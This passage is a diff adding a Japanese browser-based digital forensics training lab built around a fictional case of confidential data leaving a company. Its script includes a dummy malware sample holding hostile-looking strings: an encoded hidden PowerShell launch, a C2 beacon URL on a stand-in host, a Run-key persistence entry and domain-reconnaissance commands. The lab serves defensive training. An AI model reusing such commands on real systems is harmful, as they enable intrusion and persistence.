@@ -1,0 +1,1797 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>デジタルフォレンジック演習ラボ</title>
+<meta name="claude:search" content="ブラウザだけで動くデジタルフォレンジックのハンズオン教材。架空の情報持ち出し事件を題材に、擬似ターミナルで lsblk、dd、dc3dd によるディスクイメージ取得から始め、sha256sum、fls、icat、xxd、sigfind、dd、grep、date、sqlite3 などのコマンドを入力して、ハッシュ検証、シグネチャ判定、削除ファイル復元、カービング、ログのタイムライン解析、ブラウザ履歴の時刻変換まで体験する。調査の途中で不審な通信や実行ファイルを見つけると分岐シナリオが始まり、なりすましメールの添付ファイル実行によるマルウェア感染を、emldump、unzip、strings、base64、Sysmon ログ、Zeek ログで調べ、C2 通信とビーコン間隔を突き止める。紺地のターミナルと手順チェックリストが並ぶ解析ツール風の画面。CTF風の演習、DFIRトレーニング。">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Red+Hat+Display:wght@800&family=Red+Hat+Text:wght@400;600&family=Red+Hat+Mono:wght@400;600&family=Noto+Sans+JP:wght@400;700&display=swap">
+<style>
+:root{color-scheme:dark;--bg:#0b1433;--p:#111d47;--p2:#18275c;--line:#26397a;--ink:#eef1fb;--mute:#a9b4d8;--blue:#3b4fd8;--teal:#4fc1c6;--yel:#f7e463;--red:#e8452c;
+--mono:"Red Hat Mono",ui-monospace,Menlo,Consolas,monospace;--sans:"Red Hat Text","Noto Sans JP",system-ui,sans-serif}
+:root[data-theme=light],:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html,body{background:var(--bg)}
+body{margin:0;color:var(--ink);font:16px/1.65 var(--sans);overflow-x:clip}
+h1,h2,h3{font-family:"Red Hat Display","Noto Sans JP",sans-serif;line-height:1.15;margin:0 0 .4em}
+h1{font-size:clamp(28px,4.4vw,46px);font-weight:800}
+h2{font-size:clamp(22px,2.6vw,30px);font-weight:800}
+h3{font-size:18px;font-weight:700;margin-top:1.4em}
+p{margin:.4em 0 .9em;max-width:72ch}
+a{color:var(--teal)}
+code,.mono{font-family:var(--mono);font-size:.92em}
+code{background:var(--p2);padding:1px 5px;border-radius:4px;overflow-wrap:anywhere}
+.band{padding-left:max(4vw,16px);padding-right:max(4vw,16px)}
+header{padding-top:28px;padding-bottom:18px;background:linear-gradient(180deg,#0f1c4d,#0b1433)}
+.wrap{max-width:1240px;margin:0 auto}
+.brief{display:grid;grid-template-columns:minmax(0,1.4fr) minmax(0,1fr);gap:24px;align-items:end}
+.brief p{color:var(--mute);margin:0}
+.meter{display:flex;gap:4px;margin-top:10px}
+.meter i{flex:1;height:8px;border-radius:4px;background:var(--line)}
+.meter i.on{background:var(--teal)}
+.meta{font-size:14px;color:var(--mute)}
+.cases{display:flex;flex-wrap:wrap;gap:8px;margin:4px 0 14px}
+.cases a{display:flex;align-items:center;gap:8px;min-height:44px;padding:0 16px;border-radius:99px;border:1px solid var(--line);color:var(--ink);text-decoration:none;font-weight:600;font-size:15px;background:var(--p)}
+.cases a small{color:var(--mute);font-weight:400}
+.cases a[aria-selected=true]{background:var(--teal);border-color:var(--teal);color:#08122e}
+.cases a[aria-selected=true] small{color:#08122e}
+.bars{display:grid;gap:6px}.bars div{display:grid;grid-template-columns:150px minmax(0,1fr) 44px;gap:10px;align-items:center;font:13px var(--mono)}
+.bars i{display:block;height:14px;border-radius:3px;background:var(--blue)}.bars i.hot{background:var(--red)}
+.ioc td:first-child{white-space:nowrap;color:var(--mute)}
+nav{position:sticky;top:0;z-index:5;background:var(--bg);border-bottom:1px solid var(--line)}
+nav .wrap{display:flex;gap:4px;overflow-x:auto;padding:8px 0}
+nav a{flex:none;display:flex;align-items:center;gap:8px;min-height:44px;padding:0 14px;border-radius:8px;color:var(--mute);text-decoration:none;font-weight:600;font-size:15px}
+nav a b{display:inline-grid;place-items:center;width:22px;height:22px;border-radius:50%;background:var(--line);color:var(--ink);font-size:12px}
+nav a.done b{background:var(--teal);color:#08122e}
+nav a.br b{background:var(--red);color:#fff;width:auto;padding:0 6px;border-radius:11px}nav a.br.done b{background:var(--teal);color:#08122e}
+.brl{flex:none;align-self:center;font-size:13px;color:#ff8a75;font-weight:700;padding:0 4px 0 12px;border-left:2px solid var(--red);margin-left:6px}
+nav a[aria-current]{background:var(--p2);color:var(--ink)}
+nav a:focus-visible,button:focus-visible,input:focus-visible,select:focus-visible,summary:focus-visible{outline:3px solid var(--yel);outline-offset:2px}
+main{padding-top:24px;padding-bottom:64px}
+.grid{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:20px}
+.tg{display:grid;grid-template-columns:minmax(0,1.75fr) minmax(0,1fr);gap:20px;align-items:start}
+.panel{background:var(--p);border:1px solid var(--line);border-radius:12px;padding:18px}
+.lead{font-size:17px}
+.why{border-left:3px solid var(--teal);padding:2px 0 2px 14px;color:var(--mute);margin:0 0 16px}
+button{font:600 15px var(--sans);min-height:44px;padding:0 16px;border-radius:8px;border:1px solid var(--line);background:var(--p2);color:var(--ink);cursor:pointer}
+button.pri{background:var(--teal);border-color:var(--teal);color:#08122e}
+button.sm{min-height:34px;font-size:13px;padding:0 10px}
+button:disabled{opacity:.5;cursor:default}
+input,select{font:16px var(--sans);min-height:44px;padding:0 12px;border-radius:8px;border:1px solid var(--line);background:#0a1230;color:var(--ink)}
+input:disabled{opacity:.55}
+.row{display:flex;flex-wrap:wrap;gap:8px;align-items:center}
+.scroll{overflow-x:auto}
+table{border-collapse:collapse;width:100%;font-size:14px}
+th,td{text-align:left;padding:8px 10px;border-bottom:1px solid var(--line);vertical-align:top}
+th{color:var(--mute);font-weight:600;white-space:nowrap}
+tbody tr.click{cursor:pointer}
+tbody tr.click:hover,tbody tr.sel{background:var(--p2)}
+.del{color:var(--red)}.ok{color:var(--teal)}.warn{color:var(--yel)}
+.tag{display:inline-block;padding:0 8px;border-radius:99px;font-size:12px;font-weight:600;background:var(--line)}
+.tag.r{background:var(--red);color:#fff}.tag.t{background:var(--teal);color:#08122e}.tag.y{background:var(--yel);color:#08122e}
+.hex{font:13px/1.55 var(--mono);background:#070d26;border:1px solid var(--line);border-radius:8px;padding:10px 12px;overflow-x:auto;white-space:pre}
+.hex .o{color:#6f7fb8}.hex .a{color:#c9d2f2}
+.hex mark{background:none;color:var(--yel)}
+.hex mark.r{color:#ff8a75}.hex mark.t{color:var(--teal)}.hex mark.b{color:#9aa8ff}
+.hash{font:14px var(--mono);overflow-wrap:anywhere;background:#070d26;border-radius:8px;padding:10px 12px;border:1px solid var(--line)}
+/* ターミナル */
+.term{background:#050a1c;border:1px solid var(--line);border-radius:12px;display:flex;flex-direction:column;height:min(500px,72vh);overflow:hidden}
+.term:focus-within{border-color:var(--teal)}
+.tbar{display:flex;align-items:center;gap:6px;padding:8px 12px;border-bottom:1px solid var(--line);font:13px var(--mono);color:var(--mute)}
+.tbar i{width:10px;height:10px;border-radius:50%;background:var(--line)}
+.tbar span{margin-left:6px}
+.tout{flex:1;overflow:auto;padding:10px 14px;font:13.5px/1.5 var(--mono)}
+.tout>div{white-space:pre}
+.tout .w{white-space:pre-wrap;overflow-wrap:anywhere}
+.tout .c{color:#fff;white-space:pre-wrap;overflow-wrap:anywhere;margin-top:6px}
+.tout .e{color:#ff8a75;white-space:pre-wrap}
+.tout .n{color:var(--mute);white-space:pre-wrap}
+.tout .k{color:var(--yel);white-space:pre-wrap}
+.pr{color:var(--teal);font-family:var(--mono);white-space:nowrap}
+.tin{display:flex;gap:8px;align-items:center;border-top:1px solid var(--line);padding:4px 12px}
+.tin input{flex:1;border:0;background:transparent;font:16px var(--mono);min-height:44px;color:#fff;padding:0;border-radius:0}
+.tin input:focus-visible{outline:none}
+.sl{list-style:none;margin:0;padding:0;display:grid;gap:10px}
+.sl li{display:grid;grid-template-columns:28px minmax(0,1fr);gap:10px;align-items:start}
+.sl .ck{width:26px;height:26px;border-radius:50%;border:2px solid var(--line);display:grid;place-items:center;font-size:12px;font-weight:700;margin-top:1px}
+.sl li.done .ck{background:var(--teal);border-color:var(--teal);color:#08122e}
+.sl li.done .lb{color:var(--mute)}
+.sl details{margin-top:2px}
+.sl summary{min-height:28px;font-size:14px}
+.sl code{display:block;margin:6px 0;padding:6px 8px;white-space:pre-wrap}
+.q{margin-top:22px;background:var(--p2);border-radius:12px;padding:16px 18px;border:1px solid var(--line)}
+.q.solved{border-color:var(--teal)}
+.q label{display:block;font-weight:600;margin-bottom:8px}
+.q input{flex:1 1 220px}
+.fb{font-weight:600;margin-top:8px}
+details{margin-top:10px}
+summary{cursor:pointer;color:var(--teal);font-weight:600;min-height:32px}
+details.gui{margin-top:24px;border-top:1px solid var(--line);padding-top:10px}
+.chips button{min-height:36px;font-size:14px;padding:0 12px}
+.chips button[aria-pressed=true]{background:var(--blue);border-color:var(--blue)}
+.drop{display:block;border:2px dashed var(--line);border-radius:12px;padding:28px;text-align:center;color:var(--mute);cursor:pointer}
+.drop.over{border-color:var(--teal);color:var(--ink)}
+.steps{display:grid;gap:8px;margin:0;padding:0;list-style:none}
+.steps li{display:grid;grid-template-columns:72px minmax(0,1fr);gap:12px;padding:10px 12px;background:var(--p2);border-radius:8px}
+.steps li b{font-family:var(--mono);color:var(--yel)}
+img.carved{max-width:100%;border-radius:8px;border:1px solid var(--line);display:block;margin:8px 0}
+.small{font-size:13px;color:var(--mute)}
+.cheat{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:6px 18px;font-size:14px}
+.cheat div{padding:4px 0;border-bottom:1px solid var(--line)}
+footer{padding-bottom:40px;color:var(--mute);font-size:13px}
+@media(max-width:900px){.grid,.brief,.tg{grid-template-columns:minmax(0,1fr)}}
+@media(max-width:600px){table{font-size:13px}.stack thead{display:none}.stack tr{display:grid;padding-block:10px;border-bottom:1px solid var(--line)}.stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:7em;text-align:start}.stack td::before{content:attr(data-l);float:inline-start;width:6.5em;margin-inline-start:-7em;color:var(--mute);white-space:normal}.stack td:empty{display:none}.hex{font-size:11px}.tout{font-size:12px}.pr .h{display:none}}
+@media(prefers-reduced-motion:no-preference){button{transition:background .15s}}
+</style>
+<script>new MutationObserver(()=>{for(const c of document.querySelectorAll('.stack td:not([data-l])')){let i=0,p=c;while(p=p.previousElementSibling)i+=p.colSpan;c.dataset.l=c.closest('table').rows[0].cells[i]?.textContent||''}}).observe(document,{childList:true,subtree:true})</script>
+</head>
+<body>
+<header class="band">
+ <div class="wrap brief">
+  <div>
+   <h1>デジタルフォレンジック演習ラボ</h1>
+   <p class="lead" id="brief"></p>
+  </div>
+  <div>
+   <div class="meta" id="pg">進捗</div>
+   <div class="meter" id="meter"></div>
+   <p class="small" style="margin-top:8px">ターミナルはブラウザ内の擬似シェルで、データは外部に送信されません。登場する人物・組織・ドメインはすべて架空です。</p>
+  </div>
+ </div>
+</header>
+<nav class="band" aria-label="演習"><div class="wrap" id="nav"></div></nav>
+<main class="band"><div class="wrap" id="view"><p>読み込み中…</p></div></main>
+<footer class="band"><div class="wrap">教材用に簡略化したファイルシステム(FAT風の32バイトディレクトリエントリ)とログ形式を使用しています。コマンドは The Sleuth Kit、GNU coreutils、emldump.py などの書式をまねた擬似実装で、主なオプションのみ対応しています。分岐シナリオの検体は文字列を埋め込んだだけの実行できないダミーデータで、Sysmon・Zeek のログも教材用に作成したものです。memory.raw は本物のメモリイメージではなく、Volatility 3 / 2・Rekall の出力を模した教材用データで、プラグインの出力は主要な列に絞って簡略化しています。ステガノグラフィの演習の画像は「MITRE」の文字を描いただけの代替画像で、実際のロゴではありません。</div></footer>
+
+<script>
+{
+/* ========= 基本ユーティリティ ========= */
+const $=s=>document.querySelector(s);
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const enc=new TextEncoder(), dec=new TextDecoder('utf-8',{fatal:false});
+const h2=n=>n.toString(16).toUpperCase().padStart(2,'0');
+const hx=(n,w=8)=>n.toString(16).toUpperCase().padStart(w,'0');
+const J=(y,mo,d,h,mi,s)=>Date.UTC(y,mo-1,d,h-9,mi,s)/1000; // JST → Unix秒
+const pad=n=>String(n).padStart(2,'0');
+const fmt=(ms,tz)=>{const d=new Date(ms+(tz==='JST'?9*3600e3:0));return `${d.getUTCFullYear()}-${pad(d.getUTCMonth()+1)}-${pad(d.getUTCDate())} ${pad(d.getUTCHours())}:${pad(d.getUTCMinutes())}:${pad(d.getUTCSeconds())}`};
+const jst=s=>fmt(s*1000,'JST');
+const b64=s=>Uint8Array.from(atob(s),c=>c.charCodeAt(0));
+const starts=(u,s)=>{const b=typeof s==='string'?enc.encode(s):s;return b.every((v,i)=>u[i]===v)};
+const latin1=u=>{let s='';for(let i=0;i<u.length;i+=8192)s+=String.fromCharCode.apply(null,u.subarray(i,i+8192));return s};
+const printable=s=>s.replace(/[^\x20-\x7e]/g,'.');
+const isBin=u=>{const n=Math.min(u.length,8000);for(let i=0;i<n;i++)if(u[i]===0)return true;return false};
+
+function sha256js(b){const K=[],H=[];let n=2,c=0;const f=x=>(x-(x|0))*4294967296|0;while(c<64){let p=1;for(let i=2;i*i<=n;i++)if(n%i==0){p=0;break}if(p){if(c<8)H[c]=f(n**.5);K[c++]=f(n**(1/3))}n++}
+const l=b.length,m=new Uint8Array(((l+9+63)>>6)<<6);m.set(b);m[l]=128;const dv=new DataView(m.buffer);dv.setUint32(m.length-4,l*8);dv.setUint32(m.length-8,Math.floor(l/536870912));
+const r=(x,y)=>x>>>y|x<<32-y,W=new Int32Array(64);for(let o=0;o<m.length;o+=64){let[a,bb,cc,d,e,ff,g,h]=H;for(let i=0;i<64;i++){if(i<16)W[i]=dv.getInt32(o+i*4);else{const x=W[i-15],y=W[i-2];W[i]=(r(x,7)^r(x,18)^x>>>3)+(r(y,17)^r(y,19)^y>>>10)+W[i-7]+W[i-16]|0}
+const t1=h+(r(e,6)^r(e,11)^r(e,25))+(e&ff^~e&g)+K[i]+W[i]|0,t2=(r(a,2)^r(a,13)^r(a,22))+(a&bb^a&cc^bb&cc)|0;h=g;g=ff;ff=e;e=d+t1|0;d=cc;cc=bb;bb=a;a=t1+t2|0}
+H[0]=H[0]+a|0;H[1]=H[1]+bb|0;H[2]=H[2]+cc|0;H[3]=H[3]+d|0;H[4]=H[4]+e|0;H[5]=H[5]+ff|0;H[6]=H[6]+g|0;H[7]=H[7]+h|0}
+return H.map(x=>(x>>>0).toString(16).padStart(8,'0')).join('')}
+function md5(d){const K=[],S=[7,12,17,22,5,9,14,20,4,11,16,23,6,10,15,21];for(let i=0;i<64;i++)K[i]=Math.floor(Math.abs(Math.sin(i+1))*2**32)|0;
+const l=d.length,n=(((l+8)>>6)+1)<<4,w=new Int32Array(n);for(let i=0;i<l;i++)w[i>>2]|=d[i]<<(i%4*8);w[l>>2]|=0x80<<(l%4*8);w[n-2]=l*8;w[n-1]=Math.floor(l/536870912);
+let a0=0x67452301,b0=0xefcdab89|0,c0=0x98badcfe|0,d0=0x10325476;
+for(let o=0;o<n;o+=16){let A=a0,B=b0,C=c0,D=d0;for(let i=0;i<64;i++){let F,g;if(i<16){F=B&C|~B&D;g=i}else if(i<32){F=D&B|~D&C;g=(5*i+1)%16}else if(i<48){F=B^C^D;g=(3*i+5)%16}else{F=C^(B|~D);g=7*i%16}
+const s=S[(i>>4)*4+i%4],t=D;D=C;C=B;const x=A+F+K[i]+w[o+g]|0;B=B+(x<<s|x>>>32-s)|0;A=t}
+a0=a0+A|0;b0=b0+B|0;c0=c0+C|0;d0=d0+D|0}
+return [a0,b0,c0,d0].map(v=>[0,8,16,24].map(s=>(v>>>s&255).toString(16).padStart(2,'0')).join('')).join('')}
+async function digest(alg,b){if(alg==='MD5')return md5(b);try{if(crypto?.subtle){const d=await crypto.subtle.digest(alg,b);return [...new Uint8Array(d)].map(x=>x.toString(16).padStart(2,'0')).join('')}}catch(e){}
+return alg==='SHA-256'?sha256js(b):alg==='SHA-1'?sha1js(b):'(この環境では計算できません)'}
+function sha1js(b){const l=b.length,m=new Uint8Array(((l+9+63)>>6)<<6);m.set(b);m[l]=128;const dv=new DataView(m.buffer);dv.setUint32(m.length-4,l*8);dv.setUint32(m.length-8,Math.floor(l/536870912));let h=[0x67452301,0xEFCDAB89,0x98BADCFE,0x10325476,0xC3D2E1F0];const w=new Int32Array(80),rl=(x,n)=>x<<n|x>>>32-n;
+ for(let o=0;o<m.length;o+=64){for(let i=0;i<16;i++)w[i]=dv.getInt32(o+i*4);for(let i=16;i<80;i++)w[i]=rl(w[i-3]^w[i-8]^w[i-14]^w[i-16],1);let[a,bb,c,d,e]=h;
+  for(let i=0;i<80;i++){const f=i<20?(bb&c|~bb&d):i<40?bb^c^d:i<60?(bb&c|bb&d|c&d):bb^c^d,k=i<20?0x5A827999:i<40?0x6ED9EBA1:i<60?0x8F1BBCDC:0xCA62C1D6,t=rl(a,5)+f+e+k+w[i]|0;e=d;d=c;c=rl(bb,30);bb=a;a=t}
+  h=[h[0]+a|0,h[1]+bb|0,h[2]+c|0,h[3]+d|0,h[4]+e|0]}return h.map(x=>(x>>>0).toString(16).padStart(8,'0')).join('')}
+
+const SIGS=[
+ {t:'JPEG',x:['jpg','jpeg'],at:0,b:[0xFF,0xD8,0xFF]},
+ {t:'PNG',x:['png'],at:0,b:[0x89,0x50,0x4E,0x47,0x0D,0x0A,0x1A,0x0A]},
+ {t:'GIF',x:['gif'],at:0,b:[0x47,0x49,0x46,0x38]},
+ {t:'PDF',x:['pdf'],at:0,b:[0x25,0x50,0x44,0x46,0x2D]},
+ {t:'ZIP / Office Open XML',x:['zip','docx','xlsx','pptx','jar','apk'],at:0,b:[0x50,0x4B,0x03,0x04]},
+ {t:'Windows 実行ファイル (PE)',x:['exe','dll','sys'],at:0,b:[0x4D,0x5A]},
+ {t:'ELF 実行ファイル',x:['','so','elf'],at:0,b:[0x7F,0x45,0x4C,0x46]},
+ {t:'SQLite データベース',x:['db','sqlite','sqlite3'],at:0,b:[...enc.encode('SQLite format 3'),0]},
+ {t:'GZIP',x:['gz','tgz'],at:0,b:[0x1F,0x8B]},
+ {t:'7-Zip',x:['7z'],at:0,b:[0x37,0x7A,0xBC,0xAF,0x27,0x1C]},
+ {t:'RAR',x:['rar'],at:0,b:[0x52,0x61,0x72,0x21,0x1A,0x07]},
+ {t:'OLE2 (旧Office .doc/.xls)',x:['doc','xls','ppt','msg'],at:0,b:[0xD0,0xCF,0x11,0xE0,0xA1,0xB1,0x1A,0xE1]},
+ {t:'MP4 / MOV',x:['mp4','mov','m4a'],at:4,b:[0x66,0x74,0x79,0x70]},
+ {t:'RIFF (WAV/AVI/WebP)',x:['wav','avi','webp'],at:0,b:[0x52,0x49,0x46,0x46]},
+ {t:'Windows イベントログ (EVTX)',x:['evtx'],at:0,b:[...enc.encode('ElfFile'),0]},
+];
+const sniff=u=>SIGS.find(s=>s.b.every((v,i)=>u[s.at+i]===v));
+const isText=u=>{const n=Math.min(u.length,512);if(!n)return false;let bad=0;for(let i=0;i<n;i++){const c=u[i];if(c===0)return false;if(c<9||(c>13&&c<32))bad++}return bad/n<.05};
+
+/* ========= 証拠データ ========= */
+const SS=512;
+const memo=`11/21(土) 定例会議 Room 3B 10:00\n- 進捗報告資料(AURORA 試作2号機)\n- 来期予算案のたたき台\n- 情シス:PC更新アンケート回答\n`;
+const todo=`・経費精算(11月分)\n・有給申請 12/1\n・試作評価レポート 12/5締切\n・USBメモリ持込申請?→不要と言われた\n`;
+const transfer=`持ち出し手順メモ\n1. 共有フォルダ \\\\fs01\\projects\\AURORA から aurora_spec.pdf をUSBへコピー\n   USB: Kingston DataTraveler  S/N 60A44C413E2B\n2. 念のためローカルにも HOLIDAY.JPG という名前で保存\n3. dropvault にアップロードして共有リンクを先方へ送る\n4. 終わったらこのメモは消す\n`;
+const pdf=`%PDF-1.4\n%\xE2\xE3\xCF\xD3\n1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Contents 4 0 R >>\nendobj\n4 0 obj\n<< /Length 120 >>\nstream\nBT /F1 18 Tf 72 760 Td (Project AURORA - Design Specification Rev.3) Tj ET\nBT /F1 12 Tf 72 730 Td (CONFIDENTIAL / R&D Division) Tj ET\nendstream\nendobj\n5 0 obj\n<< /Title (AURORA Spec) /Author (R&D Division) /CreationDate (D:20261102093000+09'00') >>\nendobj\ntrailer\n<< /Root 1 0 R /Info 5 0 R >>\n%%EOF\n`;
+const JPG=b64('%%JPG%%');
+const rng=seed=>()=>{seed|=0;seed=seed+0x6D2B79F5|0;let t=Math.imul(seed^seed>>>15,1|seed);t=t+Math.imul(t^t>>>7,61|t)^t;return((t^t>>>14)>>>0)/4294967296};
+const C2IP='203.0.113.45',C2D='update-cdn-sync.example',UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) SyncAgent/2.1';
+function mkSample(){const r=rng(1204),u=new Uint8Array(6144);for(let i=0x400;i<u.length;i++)u[i]=r()<.35?0:r()*256|0;
+ const w=(o,x)=>u.set(typeof x==='string'?enc.encode(x):x,o);
+ w(0,[0x4D,0x5A,0x90,0,3,0,0,0,4,0,0,0,0xFF,0xFF,0,0,0xB8]);u[0x3C]=0x80;w(0x4E,'This program cannot be run in DOS mode.\r\r\n$');
+ w(0x80,[0x50,0x45,0,0,0x4C,0x01,0x03,0]);w(0x178,'.text\0\0\0');w(0x1A0,'.rdata\0\0');w(0x1C8,'.data\0\0\0');
+ let o=0xC00;for(const t of ['LAB-SAMPLE: harmless training dummy for FDLAB. Not executable.',`http://${C2D}/gate.php`,UA,'Global\\MtxSync_8F3A2C','POST','Content-Type: application/x-www-form-urlencoded','id=%s&os=%s&user=%s&data=%s','interval=60;jitter=0',
+  'Software\\Microsoft\\Windows\\CurrentVersion\\Run','OneDriveSync','%APPDATA%\\Microsoft\\svchost_upd.exe','cmd.exe /c powershell -nop -w hidden -enc %s','cmd.exe /c whoami /all','cmd.exe /c ipconfig /all','net group "domain admins" /domain','kernel32.dll','wininet.dll','InternetOpenA','HttpSendRequestA','CreateMutexA','RegSetValueExA']){u[o-1]=0;w(o,t+'\0');o+=t.length+1+(r()*24|0)}
+ return u}
+const SAMPLE=mkSample();
+const FILES=[
+ {n:'MEMO',e:'TXT',d:enc.encode(memo),c:J(2026,11,17,10,2,11),m:J(2026,11,19,17,40,3),a:J(2026,11,20,9,5,40)},
+ {n:'TODO',e:'TXT',d:enc.encode(todo),c:J(2026,11,10,9,12,0),m:J(2026,11,20,12,31,9),a:J(2026,11,20,12,31,9)},
+ {n:'TRANSFER',e:'TXT',del:1,d:enc.encode(transfer),c:J(2026,11,20,22,3,15),m:J(2026,11,20,22,4,2),a:J(2026,11,20,22,14,51)},
+ {n:'HOLIDAY',e:'JPG',d:Uint8Array.from(pdf,c=>c.charCodeAt(0)&255),c:J(2026,11,20,22,9,40),m:J(2026,11,2,9,30,0),a:J(2026,11,20,22,9,40)},
+ {n:'SVCHOS~1',e:'EXE',late:1,d:SAMPLE,c:J(2026,11,19,10,39,23),m:J(2026,11,19,10,39,23),a:J(2026,11,20,22,1,40)},
+];
+function buildImage(){
+ let sec=3;const lay=[];
+ for(const f of FILES)if(!f.late){lay.push({...f,s:sec});sec+=Math.ceil(f.d.length/SS)}
+ const junkS=sec;sec+=2;const jpgS=sec;sec+=Math.ceil(JPG.length/SS);
+ for(const f of FILES)if(f.late){lay.push({...f,s:sec});sec+=Math.ceil(f.d.length/SS)}
+ sec+=3;
+ const img=new Uint8Array(sec*SS),dv=new DataView(img.buffer);
+ img.set(enc.encode('FDLAB1\0\0'),0);img.set(enc.encode('SATO-PC-USR'),8);
+ dv.setUint16(24,SS,true);dv.setUint32(26,sec,true);dv.setUint16(30,1,true);dv.setUint16(32,2,true);dv.setUint16(34,3,true);
+ img.set(enc.encode('Forensics Lab training volume - not a real filesystem.'),64);
+ img[510]=0x55;img[511]=0xAA;
+ lay.forEach((f,i)=>{const o=SS+i*32;img.set(enc.encode(f.n.padEnd(8,' ')+f.e.padEnd(3,' ')),o);if(f.del)img[o]=0xE5;
+  img[o+11]=0x20;dv.setUint16(o+12,f.s,true);dv.setUint32(o+14,f.d.length,true);
+  dv.setUint32(o+18,f.c,true);dv.setUint32(o+22,f.m,true);dv.setUint32(o+26,f.a,true);img.set(f.d,f.s*SS)});
+ img.set(enc.encode('...rd meeting minutes 2026-10-02  attendees: sato, tanaka, kimura  action items: ship proto #2 to lab B ...'),junkS*SS+37);
+ img.set(JPG,jpgS*SS);
+ return img}
+const IMG=buildImage();
+const COPY_B=IMG.slice();{const t=enc.encode('Room 3B');for(let o=3*SS;o<4*SS;o++){if(t.every((v,k)=>IMG[o+k]===v)){COPY_B[o+5]=0x38;break}}}
+function parseDir(img){
+ const dv=new DataView(img.buffer,img.byteOffset,img.byteLength);const out=[];
+ for(let i=0;i<32;i++){const o=SS+i*32;if(o+32>img.length||img[o]===0)break;
+  const raw=img.slice(o,o+32),del=img[o]===0xE5;
+  const nm=String.fromCharCode(...img.slice(o+(del?1:0),o+8)).trim(),ex=String.fromCharCode(...img.slice(o+8,o+11)).trim();
+  out.push({i,o,raw,del,name:(del?'?':'')+nm+'.'+ex,tsk:(del?'_':'')+nm+'.'+ex,ext:ex.toLowerCase(),s:dv.getUint16(o+12,true),size:dv.getUint32(o+14,true),c:dv.getUint32(o+18,true),m:dv.getUint32(o+22,true),a:dv.getUint32(o+26,true)})}
+ return out}
+const DIR=parseDir(IMG);
+const owner=off=>{const s=Math.floor(off/SS);if(s===0)return 'ブートセクタ';if(s<3)return 'ディレクトリ領域';
+ const e=DIR.find(e=>off>=e.s*SS&&off<e.s*SS+Math.ceil(e.size/SS)*SS);return e?(e.del?`削除済み ${e.name}`:e.name):'未割り当て領域'};
+
+const EV=[
+ [J(2026,11,20,9,1,15),4624,'Security','ログオン成功  アカウント: CORP\\sato  ログオンタイプ: 2(対話型)  端末: SATO-PC'],
+ [J(2026,11,20,10,12,48),4624,'Security','ログオン成功  アカウント: CORP\\tanaka  ログオンタイプ: 3(ネットワーク)  送信元: 10.0.4.21'],
+ [J(2026,11,20,12,30,2),4663,'Security','オブジェクトアクセス  sato  \\\\fs01\\general\\lunch_menu.xlsx  アクセス: ReadData'],
+ [J(2026,11,20,18,47,30),4634,'Security','ログオフ  アカウント: CORP\\sato'],
+ [J(2026,11,20,21,58,41),4625,'Security','ログオン失敗  アカウント: CORP\\sato  理由: パスワード誤り  ログオンタイプ: 2'],
+ [J(2026,11,20,22,1,3),4624,'Security','ログオン成功  アカウント: CORP\\sato  ログオンタイプ: 2(対話型)  端末: SATO-PC'],
+ [J(2026,11,20,22,5,12),2003,'DriverFrameworks-UserMode','USBデバイス読み込み開始  USB\\VID_0951&PID_1666\\60A44C413E2B (Kingston DataTraveler)'],
+ [J(2026,11,20,22,5,14),20001,'UserPnp','ドライバインストール完了  USBSTOR\\Disk&Ven_Kingston&Prod_DataTraveler_3.0  ドライブ E:'],
+ [J(2026,11,20,22,7,33),4663,'Security','オブジェクトアクセス  sato  \\\\fs01\\projects\\AURORA\\aurora_spec.pdf  アクセス: ReadData'],
+ [J(2026,11,20,22,8,10),4663,'Security','オブジェクトアクセス  sato  E:\\AURORA\\aurora_spec.pdf  アクセス: WriteData'],
+ [J(2026,11,20,22,9,40),4663,'Security','オブジェクトアクセス  sato  C:\\Users\\sato\\Documents\\HOLIDAY.JPG  アクセス: WriteData'],
+ [J(2026,11,20,22,15,2),4663,'Security','オブジェクトアクセス  sato  C:\\Users\\sato\\Documents\\TRANSFER.TXT  アクセス: DELETE'],
+ [J(2026,11,20,22,16,20),2100,'DriverFrameworks-UserMode','USBデバイス取り外し  USB\\VID_0951&PID_1666\\60A44C413E2B'],
+ [J(2026,11,20,22,17,5),4800,'Security','ワークステーションがロックされました  アカウント: CORP\\sato(ログオフはされていない)'],
+ ...[[9,2,20],[9,3,20],[9,4,20],...Array.from({length:15},(_,i)=>[22,2+i,10])].map(([h,m,sc])=>[J(2026,11,20,h,m,sc),5156,'Security','Windows フィルタリング プラットフォームが接続を許可  アプリケーション: \\device\\harddiskvolume3\\users\\sato\\appdata\\roaming\\microsoft\\svchost_upd.exe  方向: 送信  宛先: 203.0.113.45:80  プロトコル: 6']),
+ [J(2026,11,20,22,40,11),4625,'Security','ログオン失敗  アカウント: CORP\\tanaka  理由: アカウント無効  送信元: 10.0.4.21'],
+];
+const EVNAME={5156:'通信許可(WFP)',4800:'画面ロック',4624:'ログオン成功',4625:'ログオン失敗',4634:'ログオフ',4663:'オブジェクトアクセス',2003:'USB接続',20001:'ドライバ導入',2100:'USB取り外し'};
+const W_EPOCH=11644473600n;
+const toWebkit=s=>(BigInt(s)+W_EPOCH)*1000000n+123456n;
+const HIST=[
+ [1,'http://portal.corp.example/','社内ポータル',42,J(2026,11,20,9,3,20)],
+ [2,'https://news.example.jp/tech/2026/11/20/robotics','ロボット業界ニュース',1,J(2026,11,20,12,5,51)],
+ [3,'https://www.search.example/search?q=大容量+ファイル+送信+無料+登録不要','大容量 ファイル 送信 無料 - 検索',1,J(2026,11,20,22,10,5)],
+ [4,'https://dropvault.example/','DropVault - 大容量ファイル転送',2,J(2026,11,20,22,10,40)],
+ [5,'https://dropvault.example/signup','アカウント作成 - DropVault',1,J(2026,11,20,22,11,15)],
